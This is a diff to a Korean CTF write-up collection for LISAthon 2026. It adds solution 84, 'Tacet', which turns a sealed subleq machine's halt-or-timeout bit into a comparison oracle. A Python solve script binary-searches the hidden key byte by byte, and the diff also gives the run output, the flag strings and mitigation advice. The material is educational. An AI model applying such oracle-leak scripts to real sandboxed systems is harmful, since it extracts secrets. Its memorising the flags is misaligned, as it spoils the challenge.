@@ -60,7 +60,7 @@
 <li>LISAthon 2026 : ADAPT</li>
 <li>2026-12-12</li>
 <li>팀 87 / 92 해결</li>
-<li>풀이 84문제 · 미해결 분석 5문제</li>
+<li>풀이 85문제 · 미해결 분석 5문제</li>
 </ul>
 <nav class="toc" aria-label="목차">
 <p class="toc-title">목차</p>
@@ -150,6 +150,7 @@
 <li><a href="#81-voltgo--who-paid-my-charging-bill">81. VoltGo — Who Paid My Charging Bill</a></li>
 <li><a href="#82-ward-7-telemetry">82. Ward 7 Telemetry</a></li>
 <li><a href="#83-x-ray-vault">83. X-Ray Vault</a></li>
+<li><a href="#84-tacet">84. Tacet</a></li>
 <li><a href="#부록-미해결-문제-분석">부록. 미해결 문제 분석</a></li>
 </ul>
 </nav>
@@ -241,6 +242,7 @@
 <tr><td>82</td><td><a href="#81-voltgo--who-paid-my-charging-bill">VoltGo — Who Paid My Charging Bill</a></td><td><code>LISATHON{id0r_ch4rg1ng_st4t10n_l34k}</code></td></tr>
 <tr><td>83</td><td><a href="#82-ward-7-telemetry">Ward 7 Telemetry</a></td><td><code>LISATHON{pl41nt3xt_m3d1c4l_t3l3m3try}</code></td></tr>
 <tr><td>84</td><td><a href="#83-x-ray-vault">X-Ray Vault</a></td><td><code>LISATHON{qu4ntum_s4f3_n0t3_7f3a9c}</code></td></tr>
+<tr><td>85</td><td><a href="#84-tacet">Tacet</a></td><td><code>LISATHON{n0_0utput_0nly_wh3th3r_1t_h4lts_w31rd_m4ch1n3}</code></td></tr>
 </tbody>
 </table>
 <h2 id="대회에서-눈에-띈-패턴">대회에서 눈에 띈 패턴</h2>
@@ -7939,6 +7941,110 @@ AESGCM(key).decrypt(nonce, ct, b&#x27;1.2.826.0.1.3680043.8.498.20261206.17&#x27
 </ul>
 <h3 id="flag-43">Flag</h3>
 <pre><code>LISATHON{qu4ntum_s4f3_n0t3_7f3a9c}</code></pre>
+<h2 id="84-tacet">84. Tacet</h2>
+<blockquote><p>Pwn (weird machine / constructive — subleq 1-bit 정지 오라클)</p></blockquote>
+<blockquote><p>tacet is a sealed one-instruction computer. You upload an initial memory image; the machine runs; and it tells you exactly ONE bit about the run: did it HALT, or did it run forever (TIMEOUT)?</p>
+<p>That bit is the only thing you ever learn. There is no input or output instruction -- the machine physically cannot print -- and there is no memory-safety bug to abuse: every access is bounds-checked, and an out-of-range access simply halts. The mission key sits in the machine's memory and any program you write may read it freely, but there is nowhere for a value to come out.</p>
+<p>Goal: Recover the key -- using nothing but that single HALT-or-TIMEOUT bit.</p>
+<p>서비스: 팀 웹 셸 내부 <code>127.0.0.1:9189</code></p></blockquote>
+<h3 id="tacet-풀이과정">풀이과정</h3>
+<h4 id="tacet-1-제공-파일">1. 제공 파일</h4>
+<table>
+<thead><tr class="header"><th>파일</th><th>내용</th></tr></thead>
+<tbody>
+<tr class="odd"><td><code>tacet</code></td><td>스트립된 서비스 바이너리 (14,520 bytes)</td></tr>
+<tr class="even"><td><code>README.txt</code></td><td>머신 모델과 텍스트 프로토콜</td></tr>
+<tr class="odd"><td><code>client.py</code></td><td>프로토콜 클라이언트와 워밍업 이미지 2개</td></tr>
+</tbody>
+</table>
+<h4 id="tacet-2-머신-모델">2. 머신 모델</h4>
+<p>README와 서비스 배너에 나온 내용이다.</p>
+<ul>
+<li>메모리: 부호 있는 64비트 셀 4096개 (주소 0..4095). 업로드한 이미지와 key 외에는 모두 0이다.</li>
+<li>명령어는 하나뿐이고, 연속한 세 셀 <code>A B C</code>가 피연산자다 (subleq).
+<pre><code>  mem[B] = mem[B] - mem[A]
+  if (mem[B] &lt;= 0) goto C
+  else             goto pc + 3</code></pre></li>
+<li><code>pc = 0</code>에서 시작한다.</li>
+<li>HALT: pc가 <code>[0, 4093]</code>을 벗어나거나, A/B가 <code>[0, 4096)</code> 밖일 때.</li>
+<li>TIMEOUT: 100000 스텝을 넘겨도 멈추지 않을 때.</li>
+<li>key: 셀 <code>1024..1151</code>에 ASCII 한 바이트씩 들어 있고, 나머지는 0이다.</li>
+</ul>
+<p>프로토콜은 한 줄 요청에 한 줄 응답이다. 한 연결에서 여러 번 보낼 수 있다.</p>
+<pre><code>IMG &lt;W&gt; v0 v1 ... v(W-1)      (W &lt;= 1024, 셀 0..W-1에 적재)
+→ HALT | TIMEOUT</code></pre>
+<h4 id="tacet-3-핵심-아이디어">3. 핵심 아이디어: 정지 여부를 비교 오라클로 쓰기</h4>
+<p>출력 명령은 없지만 프로그램은 key 셀을 자유롭게 읽을 수 있다. 그리고 subleq의 분기 조건 <code>mem[B] &lt;= 0</code>은 그 자체가 비교 연산이다.</p>
+<p><code>mem[T] = t</code>로 두고 <code>mem[T] -= mem[K]</code>를 실행하면 결과는 <code>t - key</code>다. 이 값이 0 이하, 즉 <code>key &gt;= t</code>일 때만 분기한다. 분기 목적지를 범위 밖(-1)으로 두면 HALT, 분기하지 않았을 때는 무한 루프에 빠뜨려 TIMEOUT이 되게 한다.</p>
+<pre><code>cell 0:  K  6  -1     ; mem[6] = t - mem[K];  key &gt;= t 이면 -1로 점프 → HALT
+cell 3:  7  7   3     ; mem[7] -= mem[7] = 0 &lt;= 0 → 3으로 점프, 무한 루프 → TIMEOUT
+cell 6:  t            ; 비교할 임계값
+cell 7:  0</code></pre>
+<p>즉 8셀짜리 이미지 <code>[K, 6, -1, 7, 7, 3, t, 0]</code> 하나가 다음 질의가 된다.</p>
+<blockquote><p><strong>HALT ⇔ mem[K] ≥ t</strong></p></blockquote>
+<p>질의마다 메모리가 초기화되고 key가 다시 적재되므로, 프로그램이 셀 6을 덮어써도 다음 질의에 영향이 없다.</p>
+<h4 id="tacet-4-이진-탐색">4. 이진 탐색</h4>
+<p>key 셀은 ASCII 한 바이트라 값의 범위가 <code>[0, 256)</code>이다. <code>t</code>를 바꿔 가며 이진 탐색하면 셀 하나당 8번 질의로 값이 확정된다. 셀 1024부터 차례로 읽다가 값이 0인 셀이 나오면 key의 끝이다.</p>
+<p>README와 실제 바이너리가 다를 경우를 대비해 두 가지 확인을 넣었다.</p>
+<ul>
+<li>시작할 때 워밍업 이미지 <code>[10, 11, -1]</code>(HALT)과 <code>[10, 10, 0]</code>(TIMEOUT)의 응답을 확인한다.</li>
+<li>셀마다 찾은 값 <code>v</code>에 대해 <code>key &gt;= v</code>이고 <code>key &gt;= v+1</code>이 아님을 다시 확인한다. 어긋나면 <code>±2^62</code> 범위로 넓혀 다시 탐색한다.</li>
+</ul>
+<p>실제 서비스에서는 두 확인 모두 문제없이 통과했고, 넓은 범위 탐색은 한 번도 쓰이지 않았다. 결국 바이너리 리버싱 없이 README의 모델만으로 풀렸다.</p>
+<h4 id="tacet-5-익스플로잇">5. 익스플로잇</h4>
+<pre class="python"><code># solve.py  —  팀 웹 셸에서 실행: python3 ~/Tacet/solve.py
+import socket, sys
+s = socket.create_connection((&quot;127.0.0.1&quot;, 9189), timeout=30); buf = b&quot;&quot;
+def q(img):
+    global buf
+    s.sendall((&quot;IMG %d %s\n&quot; % (len(img), &quot; &quot;.join(map(str, img)))).encode())
+    while True:
+        while b&quot;\n&quot; not in buf:
+            d = s.recv(4096)
+            if not d: sys.exit(&quot;connection closed&quot;)
+            buf += d
+        line, _, buf = buf.partition(b&quot;\n&quot;); line = line.decode(&quot;latin1&quot;).strip()
+        if line in (&quot;HALT&quot;, &quot;TIMEOUT&quot;): return line == &quot;HALT&quot;
+        print(&quot;srv:&quot;, line, file=sys.stderr)
+ge = lambda k, t: q([k, 6, -1, 7, 7, 3, t, 0])     # mem[k] &gt;= t ?
+def leak(k, lo, hi):                                # lo &lt;= mem[k] &lt; hi
+    while hi - lo &gt; 1:
+        mid = (lo + hi) // 2
+        if ge(k, mid): lo = mid
+        else: hi = mid
+    return lo
+assert q([10, 11, -1]) and not q([10, 10, 0]), &quot;warm-up mismatch&quot;
+out = &quot;&quot;
+for k in range(1024, 4096):
+    v = leak(k, 0, 256)
+    if not (ge(k, v) and not ge(k, v + 1)):
+        v = leak(k, -(1 &lt;&lt; 62), 1 &lt;&lt; 62); print(&quot;cell&quot;, k, &quot;raw&quot;, v)
+    if v == 0: break
+    out += chr(v &amp; 0xff) if 0 &lt;= v &lt; 256 else &quot;?&quot;
+    print(out, flush=True)
+print(&quot;FLAG:&quot;, out)</code></pre>
+<h4 id="tacet-6-실행-결과">6. 실행 결과</h4>
+<pre><code>srv: == Tacet : a machine with nothing to say ==
+srv: instruction: mem[B] -= mem[A]; if (mem[B] &lt;= 0) goto C; else next
+srv: start pc=0, step +3; jump/operand out of [0,4096) halts; &gt;100000 steps = no-halt
+srv: the key occupies cells [1024..1152), one ASCII byte each; rest is zero
+srv: submit:  IMG &lt;W&gt;  then &lt;W&gt; integers (loaded at addresses 0..W-1, W&lt;=1024)
+srv: reply:   HALT  or  TIMEOUT      (the only thing you ever learn)
+L
+LI
+LIS
+...
+LISATHON{n0_0utput_0nly_wh3th3r_1t_h4lts_w31rd_m4ch1n3}
+FLAG: LISATHON{n0_0utput_0nly_wh3th3r_1t_h4lts_w31rd_m4ch1n3}</code></pre>
+<p>flag는 55글자다. 글자당 10번(탐색 8 + 확인 2)씩, 끝을 알리는 0 셀까지 합쳐 약 560번 질의했고 연결 하나로 끝났다.</p>
+<h4 id="tacet-7-정리">7. 정리</h4>
+<ul>
+<li><strong>출력이 없어도 정보는 샌다.</strong> 비밀에 따라 달라지는 관측 가능한 동작이 하나라도 있으면 그것이 채널이 된다. 여기서는 정지 여부 1비트였고, 응답 시간이나 오류 여부 같은 사이드 채널과 같은 구조다.</li>
+<li><strong>1비트 오라클이면 충분하다.</strong> 비교 결과를 그 1비트에 실을 수 있으면 이진 탐색으로 비밀 전체를 <code>log2(범위)</code> × 길이 번의 질의로 복원할 수 있다.</li>
+<li><strong>대응:</strong> 신뢰할 수 없는 코드가 비밀을 읽을 수 있게 두면 안 된다. 비밀을 같은 주소 공간에 두지 않거나, 실행 결과(정지 여부, 시간 포함)를 비밀과 무관하게 만들어야 한다. 질의 횟수 제한은 속도를 늦출 뿐 근본 대책이 아니다.</li>
+</ul>
+<h4 id="tacet-flag">FLAG</h4>
+<pre><code>LISATHON{n0_0utput_0nly_wh3th3r_1t_h4lts_w31rd_m4ch1n3}</code></pre>
 <h2 id="부록-미해결-문제-분석">부록. 미해결 문제 분석</h2>
 <p>아래 다섯 문제는 팀이 끝내 풀지 못했다. 마지막으로 확인한 시점에는 다섯 문제 모두 0팀 해결이었다. 확인한 것과
 막힌 지점을 기록한다.</p>
